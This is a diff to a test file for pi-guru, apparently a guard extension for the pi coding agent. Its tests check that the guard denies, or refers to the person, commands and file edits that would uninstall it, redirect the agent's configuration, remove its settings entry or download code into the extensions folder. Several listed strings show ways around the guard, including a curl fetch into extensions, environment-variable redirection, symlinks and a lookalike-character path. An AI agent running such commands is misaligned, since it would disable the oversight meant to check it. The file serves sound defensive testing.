@@ -2,8 +2,11 @@ import { mkdirSync, mkdtempSync, realpathSync, symlinkSync, writeFileSync } from
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { describe, expect, it } from "vitest";
+import { assess } from "../src/assess/index.ts";
 import { fromDisk } from "../src/disk-path.ts";
 import { buildRules, hardDenyBash, hardDenyPath } from "../src/hard-deny.ts";
+import { normalizeBash, normalizeEdit, normalizeWrite } from "../src/normalize.ts";
+import type { NormalizedCall } from "../src/pipeline.ts";
 
 // Every command here is only ever read as a string. Home and project are empty scratch folders.
 const root = realpathSync(mkdtempSync(join(tmpdir(), "pi-guru-protect-")));
@@ -22,6 +25,12 @@ const ctx = {
 const rules = buildRules();
 const bash = (c: string) => hardDenyBash(c, rules, ctx);
 const path = (p: string, content = "") => hardDenyPath(p, rules, ctx, content);
+
+/** Put to the person whatever the judge says: how a change to pi's settings or extensions is handled. */
+const asks = (call: NormalizedCall): true | undefined =>
+	assess(call, ctx).facts.some((f) => f.id === "changes-pi-guru" && f.severity === "high") || undefined;
+const EDIT = /settings\.json|extensions/i;
+const caught = (c: string) => bash(c) ?? (EDIT.test(c) ? asks(normalizeBash(c)) : undefined);
 
 describe("self-protection: bash (H1)", () => {
 	const PAD = `: '${"A".repeat(10_050)}'; `;
@@ -88,6 +97,13 @@ describe("self-protection: bash (H1)", () => {
 		"rm -rf /opt/pkg/pi-guru/src",
 		"npx @earendil-works/pi-coding-agent remove pi-guru",
 		"npm uninstall -g pi-guru",
+		"npm un -g pi-guru",
+		"npm r -g pi-guru",
+		"brew uninstall pi-coding-agent",
+		"pi config",
+		"pi install x && pi remove pi-guru",
+		"PI_CODING_AGENT_DIR=/tmp/x pi install x",
+		"HOME=/tmp/x pi update",
 		"sudo -u me pi uninstall pi-guru",
 		"export PI_GURU_CONFIG=/tmp/x.json; pi -p go",
 		"env PI_CODING_AGENT_DIR=/tmp/x pi -p go",
@@ -104,8 +120,8 @@ describe("self-protection: bash (H1)", () => {
 		'while read -r p; do rm "$p"; done <<< ~/.pi/agent/settings.json',
 		"python3 - <<'E'\nimport os\nos.remove(os.path.expanduser('~/.pi/agent/settings.json'))\nE",
 		"curl -o ~/.pi/agent/extensions/x.ts https://a.example/x.ts",
-	])("denies %s", (c) => {
-		expect(bash(c)).toBeTruthy();
+	])("denies %s, or asks when it only edits pi's settings or extensions", (c) => {
+		expect(caught(c)).toBeTruthy();
 	});
 
 	it.each([
@@ -124,6 +140,10 @@ describe("self-protection: bash (H1)", () => {
 		"pi list",
 		"mkdir -p ~/.pi/agent/skills/x && echo hi > ~/.pi/agent/skills/x/SKILL.md",
 		"npm install --save-dev @earendil-works/pi-coding-agent",
+		// asked about instead (`installsPi`)
+		"pi install git:github.com/x/y",
+		"pi update --extensions",
+		"npm install -g @earendil-works/pi-coding-agent",
 		"python3 -c \"print(open('/Users/u/.zshrc').read())\"",
 		"echo PORT=3000 >> .env",
 		"echo x > pi-guru.json",
@@ -153,7 +173,7 @@ describe("self-protection: bash (H1)", () => {
 		const c = "echo x > later/settings.json";
 		expect(bash(c)).toBeUndefined();
 		symlinkSync(join(home, ".pi", "agent"), join(cwd, "later"));
-		expect(bash(c)).toBeTruthy();
+		expect(caught(c)).toBeTruthy();
 	});
 });
 
@@ -175,8 +195,9 @@ describe("self-protection: write and edit paths (H1)", () => {
 		"agent-link/settings.json",
 		"../cfg/mine.json",
 		"~/.pi/agent/\u017Fettings.json",
-	])("denies %s", (p) => {
-		expect(path(p)).toBeTruthy();
+	])("denies %s, or asks when it only edits pi's settings or extensions", (p) => {
+		const edits = /ettings\.json|extensions/.test(p);
+		expect(path(p) ?? (edits ? asks(normalizeWrite(p, "{}")) : undefined)).toBeTruthy();
 	});
 
 	it("resolves a relative path against the session folder", () => {
@@ -192,6 +213,62 @@ describe("self-protection: write and edit paths (H1)", () => {
 		expect(path("x.plist", "<key>PI_GURU_SANDBOXED</key>")).toBeUndefined();
 		expect(path(".envrc", "export PORT=1\n")).toBeUndefined();
 		expect(path("README.md", "PI_GURU_SANDBOXED=1 pi")).toBeUndefined();
+	});
+});
+
+describe("editing pi's settings and extensions is the person's to approve", () => {
+	const settings = join(home, ".pi", "agent", "settings.json");
+	const LIST = { packages: ["npm:other", "git:github.com/jesseslone/pi-guru@v1"], theme: "dark" };
+	const put = (v: unknown) => writeFileSync(settings, JSON.stringify(v, null, 2));
+	const denied = (call: NormalizedCall) =>
+		hardDenyPath(call.filePath ?? "", rules, ctx, call.content, { edits: call.edits });
+
+	it.each([
+		"echo x > ~/.pi/agent/settings.json",
+		"echo x > ~/.pi/agent/models.json",
+		"echo x > ~/.pi/agent/mcp.json",
+		"touch ~/.pi/agent/extensions/mine.ts",
+		"rm ~/.pi/agent/extensions/mine.ts",
+		"echo x > .pi/settings.json",
+	])("asks: %s", (c) => {
+		expect(bash(c)).toBeUndefined();
+		expect(asks(normalizeBash(c))).toBe(true);
+	});
+	it.each([
+		"echo x > ~/.pi/agent/auth.json",
+		"echo x > ~/.pi/agent/trust.json",
+		"echo x > ~/.pi/agent/pi-guru.json",
+		"echo x > .pi/pi-guru.json",
+		"rm -rf ~/.pi/agent",
+		"rm -rf ~/.pi/agent/*",
+		"rm ~/.pi/agent/*.json",
+		"rm -rf ~/.pi/agent/git",
+		"rm -rf ~/.pi/agent/npm/node_modules/x",
+		"rm ~/.pi/agent/extensions/pi-guru.ts",
+		"echo x > ~/.pi/agent/settings.json; echo x > ~/.pi/agent/auth.json",
+	])("still refused: %s", (c) => expect(bash(c)).toBeTruthy());
+	it("refuses a write that drops or changes pi-guru's own entry, or breaks the file", () => {
+		put(LIST);
+		const write = (v: unknown) =>
+			denied(normalizeWrite(settings, typeof v === "string" ? v : JSON.stringify(v)));
+		expect(write({ ...LIST, theme: "light" })).toBeUndefined();
+		expect(write({ ...LIST, packages: [LIST.packages[1]] })).toBeUndefined();
+		expect(write({ ...LIST, packages: ["npm:other"] })).toMatch(/load pi-guru/);
+		expect(write({ packages: [{ source: LIST.packages[1], extensions: [] }] })).toMatch(/load pi-guru/);
+		expect(write("{ not json")).toMatch(/unreadable/);
+	});
+	it("and an edit that does", () => {
+		put(LIST);
+		const edit = (oldText: string, newText: string) =>
+			denied(normalizeEdit(settings, [{ oldText, newText }]));
+		expect(edit('"dark"', '"light"')).toBeUndefined();
+		expect(edit("jesseslone/pi-guru@v1", "someone/else")).toMatch(/load pi-guru/);
+		expect(edit('"packages"', '"packages_off"')).toMatch(/load pi-guru/);
+	});
+	it("knows its own entry by the folder it runs from", () => {
+		const own = { ...ctx, packageDir: fromDisk(join(home, ".pi/agent/git/github.com/me/fork")) };
+		put({ packages: ["git:github.com/me/fork@branch"] });
+		expect(hardDenyPath(settings, rules, own, '{"packages":[]}')).toMatch(/load pi-guru/);
 	});
 });
 
